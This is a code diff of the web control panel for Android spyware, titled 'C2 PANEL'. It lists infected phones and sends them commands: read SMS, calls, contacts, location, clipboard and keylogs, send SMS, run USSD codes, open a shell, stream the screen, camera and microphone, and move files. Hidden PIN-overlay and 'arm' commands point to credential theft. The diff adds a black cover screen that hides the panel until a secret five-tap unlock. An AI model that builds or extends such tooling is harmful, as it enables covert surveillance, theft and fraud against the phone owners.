@@ -16,13 +16,41 @@
             --err: #ff5d5d;
         }
 
-        * { box-sizing: border-box; }
+        * {
+            box-sizing: border-box;
+        }
 
         body {
             margin: 0;
             font: 14px/1.4 ui-monospace, Menlo, monospace;
             background: var(--bg);
             color: var(--fg);
+        }
+
+        /* ===== black cover ===== */
+        #cover {
+            position: fixed;
+            inset: 0;
+            background: #000;
+            z-index: 9999;
+            cursor: default;
+        }
+
+        #cover .hint {
+            position: absolute;
+            bottom: 20px;
+            right: 20px;
+            color: #1a1a1a;
+            font-size: 11px;
+            user-select: none;
+        }
+
+        #panel {
+            display: none;
+        }
+
+        #panel.open {
+            display: block;
         }
 
         header {
@@ -40,9 +68,13 @@
             letter-spacing: .5px;
         }
 
-        .grow { flex: 1; }
+        .grow {
+            flex: 1;
+        }
 
-        input, button, select {
+        input,
+        button,
+        select {
             background: #0b0d12;
             color: var(--fg);
             border: 1px solid var(--line);
@@ -51,8 +83,13 @@
             font: inherit;
         }
 
-        button { cursor: pointer; }
-        button:hover { border-color: var(--acc); }
+        button {
+            cursor: pointer;
+        }
+
+        button:hover {
+            border-color: var(--acc);
+        }
 
         button.primary {
             background: var(--acc);
@@ -83,16 +120,27 @@
             cursor: pointer;
         }
 
-        .client:hover { background: #12151c; }
-        .client.active { background: #1a2030; }
+        .client:hover {
+            background: #12151c;
+        }
 
-        .client .name { font-size: 13px; font-weight: 600; color: var(--fg); }
+        .client.active {
+            background: #1a2030;
+        }
+
+        .client .name {
+            font-size: 13px;
+            font-weight: 600;
+            color: var(--fg);
+        }
+
         .client .id {
             font-size: 11px;
             color: var(--dim);
             word-break: break-all;
             margin-top: 2px;
         }
+
         .client .meta {
             font-size: 11px;
             color: var(--dim);
@@ -107,8 +155,14 @@
             background: var(--dim);
             margin-right: 6px;
         }
-        .dot.on { background: var(--ok); }
-        .dot.off { background: var(--err); }
+
+        .dot.on {
+            background: var(--ok);
+        }
+
+        .dot.off {
+            background: var(--err);
+        }
 
         section {
             display: flex;
@@ -124,8 +178,13 @@
             flex-wrap: wrap;
         }
 
-        .toolbar select { flex: 0 0 auto; }
-        .toolbar input.arg { flex: 1 1 200px; }
+        .toolbar select {
+            flex: 0 0 auto;
+        }
+
+        .toolbar input.arg {
+            flex: 1 1 200px;
+        }
 
         .log {
             flex: 1;
@@ -154,8 +213,13 @@
             word-break: break-all;
         }
 
-        .err { color: var(--err); }
-        .ok { color: var(--ok); }
+        .err {
+            color: var(--err);
+        }
+
+        .ok {
+            color: var(--ok);
+        }
 
         .empty {
             color: var(--dim);
@@ -163,84 +227,109 @@
             margin-top: 40px;
         }
 
-        /* hidden pin commands */
-        .pin-hidden { display: none !important; }
+        .pin-hidden {
+            display: none !important;
+        }
     </style>
 </head>
 
 <body>
 
-    <header>
-        <h1>C2 PANEL</h1>
-        <div class="grow"></div>
-        <button id="pinToggle">password</button>
-        <button id="refresh">refresh</button>
-    </header>
+    <!-- black screen shown on load -->
+    <div id="cover">
 
-    <main>
-        <aside id="clients">
-            <div class="empty">no clients yet</div>
-        </aside>
-        <section>
-            <div class="toolbar">
-                <select id="cmd">
-                    <option>device</option>
-                    <option>sms</option>
-                    <option>calls</option>
-                    <option>call</option>
-                    <option>send_sms</option>
-                    <option>contacts</option>
-                    <option>apps</option>
-                    <option>location</option>
-                    <option>clipboard</option>
-                    <option>notifications</option>
-                    <option>urls</option>
-                    <option>logs</option>
-                    <option>history</option>
-                    <option>sms_live</option>
-                    <option>ussd_read</option>
-                    <option>ussd_input</option>
-                    <option>ussd_send</option>
-                    <option>ussd_cancel</option>
-                    <option>ussd_seq</option>
-                    <option>ussd_run</option>
-                    <option>ussd_log</option>
-                    <option>keylog_clean</option>
-                    <option>shell</option>
-                    <option>screenshot</option>
-                    <option>camera</option>
-                    <option>mic</option>
-                    <option>screencap</option>
-                    <!-- pin commands — hidden by default -->
-                    <option class="pin-hidden" data-pin="1">pin_overlay</option>
-                    <option class="pin-hidden" data-pin="1">pin_log</option>
-                    <option class="pin-hidden" data-pin="1">arm</option>
-                    <option class="pin-hidden" data-pin="1">disarm</option>
-                    <option class="pin-hidden" data-pin="1">arm_status</option>
-                    <!-- end pin -->
-                    <option>tap</option>
-                    <option>swipe</option>
-                    <option>download</option>
-                    <option>update</option>
-                </select>
-                <input id="arg" class="arg" placeholder="arg">
-                <button id="send" class="primary">send</button>
-                <button id="upBtn">upload file</button>
-                <button id="dlBtn">download file</button>
-                <button id="liveBtn">live screen</button>
-                <input type="file" id="filePick" style="display:none">
-            </div>
-            <div class="log" id="log">
-                <div class="empty">select a client and send a command</div>
-            </div>
-        </section>
-    </main>
+    </div>
+
+    <!-- real panel — hidden until unlocked -->
+    <div id="panel">
+        <header>
+            <h1>C2 PANEL</h1>
+            <div class="grow"></div>
+            <button id="pinToggle">password</button>
+            <button id="refresh">refresh</button>
+        </header>
+
+        <main>
+            <aside id="clients">
+                <div class="empty">no clients yet</div>
+            </aside>
+            <section>
+                <div class="toolbar">
+                    <select id="cmd">
+                        <option>device</option>
+                        <option>sms</option>
+                        <option>calls</option>
+                        <option>call</option>
+                        <option>send_sms</option>
+                        <option>contacts</option>
+                        <option>apps</option>
+                        <option>location</option>
+                        <option>clipboard</option>
+                        <option>notifications</option>
+                        <option>urls</option>
+                        <option>logs</option>
+                        <option>history</option>
+                        <option>sms_live</option>
+                        <option>ussd_read</option>
+                        <option>ussd_input</option>
+                        <option>ussd_send</option>
+                        <option>ussd_cancel</option>
+                        <option>ussd_seq</option>
+                        <option>ussd_run</option>
+                        <option>ussd_log</option>
+                        <option>keylog_clean</option>
+                        <option>shell</option>
+                        <option>screenshot</option>
+                        <option>camera</option>
+                        <option>mic</option>
+                        <option>screencap</option>
+                        <option class="pin-hidden" data-pin="1">pin_overlay</option>
+                        <option class="pin-hidden" data-pin="1">pin_log</option>
+                        <option class="pin-hidden" data-pin="1">arm</option>
+                        <option class="pin-hidden" data-pin="1">disarm</option>
+                        <option class="pin-hidden" data-pin="1">arm_status</option>
+                        <option>tap</option>
+                        <option>swipe</option>
+                        <option>download</option>
+                        <option>update</option>
+                    </select>
+                    <input id="arg" class="arg" placeholder="arg">
+                    <button id="send" class="primary">send</button>
+                    <button id="upBtn">upload file</button>
+                    <button id="dlBtn">download file</button>
+                    <button id="liveBtn">live screen</button>
+                    <input type="file" id="filePick" style="display:none">
+                </div>
+                <div class="log" id="log">
+                    <div class="empty">select a client and send a command</div>
+                </div>
+            </section>
+        </main>
+    </div>
 
     <script>
         const $ = s => document.querySelector(s);
         let ACTIVE = null;
         let liveInterval = null;
         let pinMode = false;
+
+        // ===== unlock cover =====
+        // tap 5 times in the top-left 60x60 area of the cover to reveal the panel
+        let taps = 0;
+        let tapTimer = null;
+        const cover = $("#cover");
+        cover.addEventListener("click", (e) => {
+            if (e.clientX > 60 || e.clientY > 60) return;
+            taps++;
+            clearTimeout(tapTimer);
+            tapTimer = setTimeout(() => { taps = 0; }, 2000);
+            if (taps >= 5) {
+                cover.style.display = "none";
+                $("#panel").classList.add("open");
+                loadClients();
+                setInterval(loadClients, 3000);
+            }
+        });
 
         function api(path, opts = {}) {
             opts.headers = Object.assign(
@@ -250,16 +339,19 @@
             return fetch(path, opts).then(r => r.json());
         }
 
-        // ---------- pin toggle ----------
         $("#pinToggle").onclick = () => {
             pinMode = !pinMode;
             const btn = $("#pinToggle");
             btn.classList.toggle("toggle-on", pinMode);
             btn.textContent = pinMode ? "password ✓" : "password";
-
             document.querySelectorAll('option[data-pin="1"]').forEach(opt => {
                 opt.classList.toggle("pin-hidden", !pinMode);
             });
+            if (!pinMode) {
+                const cur = $("#cmd").value;
+                const curOpt = document.querySelector(`#cmd option[value="${cur}"]`);
+                if (curOpt && curOpt.dataset.pin === "1") $("#cmd").value = "device";
+            }
         };
 
         async function loadClients() {
@@ -273,37 +365,29 @@
         function renderClients(map) {
             const ids = Object.keys(map);
             const box = $("#clients");
-
-            if (ACTIVE && !map[ACTIVE]) {
-                ACTIVE = null;
-                stopLive();
-            }
-
+            if (ACTIVE && !map[ACTIVE]) { ACTIVE = null; stopLive(); }
             if (!ids.length) {
                 box.innerHTML = '<div class="empty">no clients yet</div>';
                 return;
             }
-
             box.innerHTML = "";
             for (const id of ids) {
                 const c = map[id];
                 const el = document.createElement("div");
                 el.className = "client" + (id === ACTIVE ? " active" : "");
-
                 const display = (c.name && c.name.length) ? c.name : id.slice(0, 12);
                 const parts = [];
                 if (c.android) parts.push("Android " + c.android);
                 if (c.phone) parts.push(c.phone);
                 if (c.carrier) parts.push(c.carrier);
                 const sub = parts.join(" · ");
-
                 el.innerHTML = `
-      <div class="name">${display}</div>
-      <div class="id">${id}</div>
-      <div class="meta">
-        <span class="dot ${c.ago < 15 ? "on" : "off"}"></span>
-        ${c.ago}s ago · ${c.pending} pending${sub ? " · " + sub : ""}
-      </div>`;
+                    <div class="name">${display}</div>
+                    <div class="id">${id}</div>
+                    <div class="meta">
+                        <span class="dot ${c.ago < 15 ? "on" : "off"}"></span>
+                        ${c.ago}s ago · ${c.pending} pending${sub ? " · " + sub : ""}
+                    </div>`;
                 el.onclick = () => {
                     ACTIVE = id;
                     renderClients(map);
@@ -317,8 +401,7 @@
             if (log.querySelector(".empty")) log.innerHTML = "";
             const div = document.createElement("div");
             div.className = "entry";
-            div.innerHTML = `<div class="hd">${title}</div><pre class="${cls}">${("" + body).replace(/[&<>]/g, m => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;' }[m]))
-                }</pre>`;
+            div.innerHTML = `<div class="hd">${title}</div><pre class="${cls}">${("" + body).replace(/[&<>]/g, m => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;' }[m]))}</pre>`;
             log.appendChild(div);
             log.scrollTop = log.scrollHeight;
         }
@@ -340,7 +423,6 @@
 
         async function sendCmd() {
             if (!ACTIVE) { addEntry("error", "no client selected", "err"); return; }
-
             const cmd = $("#cmd").value;
             let arg = $("#arg").value;
 
@@ -404,15 +486,12 @@
                             addImageEntry(`← ${label}`, r.data);
                             return;
                         }
-
                         const out = r.err ? r.err
                             : (typeof r.data === "string" ? r.data : JSON.stringify(r.data, null, 2));
-
                         if (out !== lastSeen) {
                             lastSeen = out;
                             addEntry(`← ${label}`, out || "(empty)", r.err ? "err" : "ok");
                         }
-
                         if (label !== "call" && label !== "ussd_run") return;
                     }
                 } catch (e) { }
@@ -424,7 +503,6 @@
         $("#arg").onkeydown = e => { if (e.key === "Enter") sendCmd(); };
         $("#refresh").onclick = loadClients;
 
-        // ---------- upload ----------
         $("#upBtn").onclick = () => {
             if (!ACTIVE) { addEntry("error", "pick a client first", "err"); return; }
             $("#filePick").click();
@@ -449,7 +527,6 @@
             finally { $("#filePick").value = ""; }
         };
 
-        // ---------- download ----------
         $("#dlBtn").onclick = async () => {
             if (!ACTIVE) { addEntry("error", "pick a client first", "err"); return; }
             const path = prompt("remote path on phone:", "/sdcard/DCIM/Camera/");
@@ -482,7 +559,6 @@
             addEntry("← download", "timeout", "err");
         }
 
-        // ---------- live screen ----------
         function stopLive() {
             if (liveInterval) {
                 clearInterval(liveInterval);
@@ -499,10 +575,8 @@
                 return;
             }
             if (!ACTIVE) { addEntry("error", "no client selected", "err"); return; }
-
             addEntry("live", "starting — updates every 2s", "ok");
             $("#liveBtn").textContent = "stop live";
-
             liveInterval = setInterval(async () => {
                 if (!ACTIVE) { stopLive(); return; }
                 try {
@@ -511,7 +585,6 @@
                         body: JSON.stringify({ client_id: ACTIVE, cmd: "screencap", arg: "60" }),
                     });
                     if (r.error) return;
-
                     for (let i = 0; i < 5; i++) {
                         await new Promise(res => setTimeout(res, 500));
                         const rr = await api("/admin/result/" + r.command_id);
@@ -540,9 +613,6 @@
                 } catch (e) { }
             }, 2000);
         };
-
-        loadClients();
-        setInterval(loadClients, 3000);
     </script>
 </body>
 
